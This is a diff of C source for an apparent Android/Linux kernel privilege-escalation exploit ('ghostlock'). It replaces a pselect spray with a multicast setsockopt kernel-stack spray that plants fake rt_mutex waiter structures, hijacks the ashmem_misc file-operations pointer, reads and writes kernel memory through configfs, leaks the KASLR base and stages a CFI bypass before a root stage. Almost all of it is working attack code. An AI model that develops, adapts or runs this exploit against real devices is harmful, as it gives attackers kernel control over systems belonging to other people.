@@ -1,6 +1,14 @@
 #include "common.h"
 
-#define PSELECT_CFI_ROUTE_ATTEMPTS 24
+#include <netinet/in.h>
+
+#ifndef MCAST_JOIN_SOURCE_GROUP
+#define MCAST_JOIN_SOURCE_GROUP 46
+#endif
+
+#define MCAST_CFI_STAMP_GSR_WAITER_OFF 0xa0
+#define MCAST_CFI_STAMP_BUF_SZ 264
+#define MCAST_CFI_STAMP_ROUNDS 200000
 
 atomic_int cfi_stage_done;
 ssize_t cfi_write_ret = -1;
@@ -33,150 +41,92 @@ uint64_t slide_bootid_before;
 uint64_t slide_bootid_after;
 uint64_t slide_bootid_want;
 ssize_t slide_bootid_restore_ret = -1;
+atomic_int cfi_stamp_active;
+atomic_int cfi_stamp_hold;
+atomic_int cfi_stamp_ready;
+atomic_int cfi_consume_done;
+static int cfi_stamp_fd = -1;
+static unsigned char cfi_stamp_buf[MCAST_CFI_STAMP_BUF_SZ];
 
-static int route_delay_usec(int attempt) {
-  static const int delays[] = {
-    50000, 30000, 70000, 10000, 100000, 150000, 20000, 120000,
+static void cfi_stamp_build(void) {
+  uint64_t waiter[10] = {
+    fake_fops,                       /* tree_entry.rb_parent_color = P */
+    0,                               /* tree_entry.rb_right = NULL */
+    text_addr(ASHMEM_MISC_FOPS),     /* tree_entry.rb_left = C */
+    fake_fops,                       /* pi_tree_entry.rb_parent_color = P */
+    0,                               /* pi_tree_entry.rb_right = NULL */
+    text_addr(ASHMEM_MISC_FOPS),     /* pi_tree_entry.rb_left = C */
+    fake_task,                       /* waiter->task */
+    fake_lock,                       /* waiter->lock */
+    FAKE_WAITER_PRIO,                /* waiter->prio */
+    0,                               /* waiter->deadline */
   };
-
-  int count = (int)(sizeof(delays) / sizeof(delays[0]));
-  return delays[(attempt - 1) % count];
+  memset(cfi_stamp_buf, 0, sizeof(cfi_stamp_buf));
+  memcpy(cfi_stamp_buf + MCAST_CFI_STAMP_GSR_WAITER_OFF,
+         waiter, sizeof(waiter));
 }
 
-void fdset_put_word(fd_set *set, int word, uint64_t value) {
-  unsigned long *bits = (unsigned long *)set;
-  bits[word] = (unsigned long)value;
-}
-
-uint64_t fdset_get_word(const fd_set *set, int word) {
-  const unsigned long *bits = (const unsigned long *)set;
-  return bits[word];
-}
-
-void open_selected_fds(
-    fd_set *in, fd_set *out, fd_set *ex, int read_fd, int write_fd) {
-  int high_write = fcntl(write_fd, F_DUPFD, PSELECT_ROUTE_NFDS + 32);
-  if (high_write < 0) {
-    pr_warning("pselect F_DUPFD write errno=%d\n", errno);
-    return;
-  }
-  for (int fd = 0; fd < PSELECT_ROUTE_NFDS; fd++) {
-    if (FD_ISSET(fd, in) || FD_ISSET(fd, out) || FD_ISSET(fd, ex)) {
-      dup2(high_write, fd);
-    }
-  }
-  close(high_write);
-  dup2(read_fd, PSELECT_ROUTE_NFDS - 1);
-  FD_SET(PSELECT_ROUTE_NFDS - 1, ex);
-}
-
-void prepare_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
-  FD_ZERO(in);
-  FD_ZERO(out);
-  FD_ZERO(ex);
-
-  fdset_put_word(in, 0, fake_w0);
-  fdset_put_word(in, 1, 0);
-  fdset_put_word(in, 2, 0);
-  fdset_put_word(in, 3, 0);
-  fdset_put_word(ex, 0, text_addr(INIT_TASK));
-  fdset_put_word(ex, 1, fake_lock);
-  fdset_put_word(ex, 2, 3);
-  fdset_put_word(ex, 3, 0);
-}
-
-void do_pselect_fake_lock_route(void) {
+void do_mcast_fake_lock_route(void) {
   if (!page_base || !fake_lock || !fake_fops) {
     cfi_last_step = 30;
     cfi_last_errno = 0;
-    pr_error("pselect route missing kernel page base=%016zx lock=%016zx fops=%016zx\n",
+    pr_error("mcast route missing kernel page base=%016zx lock=%016zx fops=%016zx\n",
              page_base, fake_lock, fake_fops);
     return;
   }
-
-  int calls = 0;
-  int success = 0;
-  int route_verified = 0;
-  for (int route_attempt = 1; route_attempt <= PSELECT_CFI_ROUTE_ATTEMPTS;
-       route_attempt++) {
-    if (route_attempt != 1) {
-      page_base = prepare_good_kernel_page(PAGE_PAYLOAD_FOPS);
-      if (!page_base || !fake_lock || !fake_fops) {
-        cfi_last_step = 34;
-        cfi_last_errno = errno;
-        pr_error("pselect retry page prepare failed attempt=%d base=%016zx "
-                 "lock=%016zx fops=%016zx\n",
-                 route_attempt, page_base, fake_lock, fake_fops);
-        break;
-      }
-    }
-
-    int pipefd[2];
-    SYSCHK(pipe(pipefd));
-    int high_read = fcntl(pipefd[0], F_DUPFD, PSELECT_ROUTE_NFDS + 16);
-    if (high_read < 0) {
-      cfi_last_step = 31;
-      cfi_last_errno = errno;
-      pr_error("pselect F_DUPFD read errno=%d\n", errno);
-      close(pipefd[0]);
-      close(pipefd[1]);
-      break;
-    }
-
-    fd_set in;
-    fd_set out;
-    fd_set ex;
-    prepare_pselect_fdsets(&in, &out, &ex);
-    open_selected_fds(&in, &out, &ex, high_read, pipefd[1]);
-
-    atomic_store(&consumer_calls, 0);
-    atomic_store(&consumer_success, 0);
-    atomic_store(&punch_consume_stop, 0);
-    int delay_usec = route_delay_usec(route_attempt);
-    atomic_store(&main_route_delay_usec, delay_usec);
-    atomic_store(&punch_consume_go, route_attempt);
-
-    struct timespec timeout = {
-      .tv_sec = PSELECT_TIMEOUT_SEC,
-      .tv_nsec = 0,
-    };
-    struct timespec *timeoutp = &timeout;
-
-    errno = 0;
-    int ret = pselect(PSELECT_ROUTE_NFDS, &in, &out, &ex, timeoutp, NULL);
-    int saved_errno = errno;
-    atomic_store(&punch_consume_go, 0);
-    calls = atomic_load(&consumer_calls);
-    success = atomic_load(&consumer_success);
-    pr_info("pselect returned attempt=%d ret=%d errno=%d calls=%d success=%d delay=%d\n",
-            route_attempt, ret, saved_errno, calls, success, delay_usec);
-
-    int route_signal = calls > 0 && success > 0;
-    if (route_signal) {
-      if (try_cfi_stage()) {
-        cfi_last_step = 0;
-        route_verified = 1;
-      } else if (!cfi_last_step) {
-        cfi_last_step = 32;
-      }
-    } else if (!route_verified) {
-      cfi_last_step = 33;
-      cfi_last_errno = saved_errno;
-    }
-
-    close(high_read);
-    close(pipefd[0]);
-    close(pipefd[1]);
-
-    if (route_verified || cfi_dirty_seen || !route_signal) {
-      break;
-    }
-    pr_info("pselect cfi miss attempt=%d/%d step=%d errno=%d; refreshing FOPS page\n",
-            route_attempt, PSELECT_CFI_ROUTE_ATTEMPTS, cfi_last_step,
-            cfi_last_errno);
+  cfi_stamp_fd = socket(AF_INET, SOCK_DGRAM, 0);
+  if (cfi_stamp_fd < 0) {
+    cfi_last_step = 31;
+    cfi_last_errno = errno;
+    pr_error("mcast stamp socket failed errno=%d\n", errno);
+    return;
   }
-  pr_info("pselect route done calls=%d success=%d step=%d errno=%d\n",
-          calls, success, cfi_last_step, cfi_last_errno);
+
+  cfi_stamp_build();
+  atomic_store(&consumer_calls, 0);
+  atomic_store(&consumer_success, 0);
+  atomic_store(&punch_consume_stop, 0);
+  atomic_store(&cfi_stamp_hold, 0);
+  atomic_store(&cfi_stamp_ready, 0);
+  atomic_store(&cfi_consume_done, 0);
+  atomic_store(&cfi_stamp_active, 1);
+  atomic_store(&main_route_delay_usec, PSELECT_ENTER_DELAY_USEC);
+  atomic_store(&punch_consume_go, 1);
+
+  pr_info("mcast stamp start waiter=%d P=%016zx C=%016zx lock=%016zx rounds=%d\n",
+          atomic_load(&waiter_tid), fake_fops,
+          text_addr(ASHMEM_MISC_FOPS), fake_lock, MCAST_CFI_STAMP_ROUNDS);
+  for (int i = 0; i < MCAST_CFI_STAMP_ROUNDS; i++) {
+    if (atomic_load(&cfi_stamp_hold)) {
+      break;
+    }
+    (void)setsockopt(cfi_stamp_fd, IPPROTO_IP, MCAST_JOIN_SOURCE_GROUP,
+                     cfi_stamp_buf, sizeof(cfi_stamp_buf));
+    atomic_store(&cfi_stamp_ready, 1);
+  }
+
+  /* Keep the final optval copy resident on this thread's kernel stack while
+   * the one sched_setattr PI walk consumes it. */
+  int spin = 0;
+  while (!atomic_load(&cfi_consume_done) && spin++ < 100000000) {
+    __asm__ volatile("yield" ::: "memory");
+  }
+  atomic_store(&punch_consume_go, 0);
+  atomic_store(&cfi_stamp_active, 0);
+  int calls = atomic_load(&consumer_calls);
+  int success = atomic_load(&consumer_success);
+  SYSCHK(close(cfi_stamp_fd));
+  cfi_stamp_fd = -1;
+  pr_info("mcast route done calls=%d success=%d done=%d step=%d\n",
+          calls, success, atomic_load(&cfi_consume_done), cfi_last_step);
+  if (calls == 0 || success == 0 || !atomic_load(&cfi_consume_done)) {
+    cfi_last_step = 33;
+    cfi_last_errno = errno;
+    return;
+  }
+  if (!try_cfi_stage() && !cfi_last_step) {
+    cfi_last_step = 32;
+  }
 }
 
 int repair_fake_fops_llseek(int fd) {
@@ -223,7 +173,9 @@ int refresh_fake_fops_text(int fd) {
 }
 
 int leak_kernel_base(int fd) {
-  kaslr_fops_alias = p0_data_alias(ASHMEM_FOPS);
+  /* The slide stage ran before this CFI stage. Read the image mapping
+   * directly so this check does not depend on guessed memstart/P0 values. */
+  kaslr_fops_alias = text_addr(ASHMEM_FOPS);
   kaslr_open_ptr = kernel_read64(fd, kaslr_fops_alias + FOPS_OPEN_OFF);
   kaslr_ioctl_ptr = kernel_read64(fd, kaslr_fops_alias + FOPS_IOCTL_OFF);
   kaslr_mmap_ptr = kernel_read64(fd, kaslr_fops_alias + FOPS_MMAP_OFF);
@@ -266,8 +218,8 @@ int leak_kernel_base(int fd) {
 }
 
 int restore_slide_boot_id(int fd) {
-  uintptr_t boot_id_data = SLIDE_RANDOM_BOOT_ID_DATA;
-  slide_bootid_want = slide_canon_addr(SLIDE_SYSCTL_BOOTID);
+  uintptr_t boot_id_data = text_addr(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE);
+  slide_bootid_want = text_addr(SLIDE_SYSCTL_BOOTID_IMAGE);
   configfs_read_once(
       fd, boot_id_data, &slide_bootid_before, sizeof(slide_bootid_before));
   slide_bootid_restore_ret =
@@ -301,7 +253,10 @@ int try_cfi_stage(void) {
     return 0;
   }
 
-  uintptr_t misc_fops = data_addr(ASHMEM_MISC_FOPS);
+  /* KASLR was resolved before entering this route; use the canonical
+   * kernel image mapping instead of an unverified linear-map alias. */
+  uintptr_t misc_fops = text_addr(ASHMEM_MISC_FOPS);
+  uint64_t original_fops = text_addr(ASHMEM_FOPS);
   uint64_t pre_fops = 0;
   ssize_t pre_rb = configfs_read_once(
       fd, misc_fops, &pre_fops, sizeof(pre_fops));
@@ -311,6 +266,10 @@ int try_cfi_stage(void) {
     cfi_last_errno = errno;
     goto fail;
   }
+  /* The kernel fops pointer is already redirected to our temporary table.
+   * Restore it on every later error path, including a failed probe write. */
+  dirty = 1;
+  cfi_dirty_seen = 1;
 
   char payload[] = "CFI_FRIENDLY_CONFIGFS_BIN_WRITE_OK";
   ssize_t n =
@@ -322,9 +281,6 @@ int try_cfi_stage(void) {
     cfi_last_errno = errno;
     goto fail;
   }
-  dirty = 1;
-  cfi_dirty_seen = 1;
-
   if (!repair_fake_fops_llseek(fd)) {
     cfi_last_step = 2;
     cfi_last_errno = errno;
@@ -367,6 +323,41 @@ int try_cfi_stage(void) {
     goto fail;
   }
 
+  /* First target-side diagnostic stops after the CFI read/write and KASLR
+   * checks. It restores ashmem_misc.fops and clears the temporary table owner
+   * without entering the unverified pipe/root stage. */
+  const char *cfi_only = getenv("GHOSTLOCK_CFI_ONLY");
+  if (cfi_only && strcmp(cfi_only, "1") == 0) {
+    ssize_t restore = configfs_write_once(
+        fd, misc_fops, &original_fops, sizeof(original_fops));
+    cfi_restore_ret = restore;
+    uint64_t after = 0;
+    ssize_t ra = configfs_read_once(fd, misc_fops, &after, sizeof(after));
+    fops_after = after;
+    if (restore != (ssize_t)sizeof(original_fops) ||
+        ra != (ssize_t)sizeof(after) || after != original_fops) {
+      cfi_last_step = 5;
+      cfi_last_errno = errno;
+      goto fail;
+    }
+
+    uint64_t null_owner = 0;
+    cfi_owner_ret = configfs_write_once(
+        fd, fake_fops, &null_owner, sizeof(null_owner));
+    SYSCHK(close(fd));
+    if (cfi_owner_ret != (ssize_t)sizeof(null_owner)) {
+      cfi_last_step = 7;
+      cfi_last_errno = errno;
+      return 0;
+    }
+    cfi_last_step = 0;
+    cfi_last_errno = 0;
+    atomic_store(&cfi_stage_done, 1);
+    pr_success("cfi-only-pass pid=%d restored_fops=%016llx\n",
+               getpid(), (unsigned long long)after);
+    return 1;
+  }
+
   int installed = 0;
   pipe_stage_attempts = 0;
   for (int attempt = 0; attempt < PIPE_MAX_ATTEMPTS; attempt++) {
@@ -390,7 +381,6 @@ int try_cfi_stage(void) {
     goto fail;
   }
 
-  uint64_t original_fops = canon_addr(ASHMEM_FOPS);
   ssize_t restore = configfs_write_once(
       fd, misc_fops, &original_fops, sizeof(original_fops));
   cfi_restore_ret = restore;
@@ -403,7 +393,7 @@ int try_cfi_stage(void) {
   uint64_t after = 0;
   ssize_t ra = configfs_read_once(fd, misc_fops, &after, sizeof(after));
   fops_after = after;
-  if (ra != (ssize_t)sizeof(after) || after != canon_addr(ASHMEM_FOPS)) {
+  if (ra != (ssize_t)sizeof(after) || after != text_addr(ASHMEM_FOPS)) {
     cfi_last_step = 6;
     cfi_last_errno = errno;
     goto fail;
@@ -427,14 +417,10 @@ int try_cfi_stage(void) {
 
 fail:
   if (dirty) {
-    uint64_t original_fops_fail = p0_data_alias(ASHMEM_FOPS);
-    if (kaslr_done) {
-      original_fops_fail = canon_addr(ASHMEM_FOPS);
-    }
     cfi_restore_ret = configfs_write_once(
-        fd, misc_fops, &original_fops_fail, sizeof(original_fops_fail));
+        fd, misc_fops, &original_fops, sizeof(original_fops));
     if (can_read_back &&
-        cfi_restore_ret == (ssize_t)sizeof(original_fops_fail)) {
+        cfi_restore_ret == (ssize_t)sizeof(original_fops)) {
       uint64_t after_fail = 0;
       if (configfs_read_once(fd, misc_fops, &after_fail, sizeof(after_fail)) ==
           (ssize_t)sizeof(after_fail)) {
@@ -448,3 +434,4 @@ fail:
   SYSCHK(close(fd));
   return 0;
 }
+
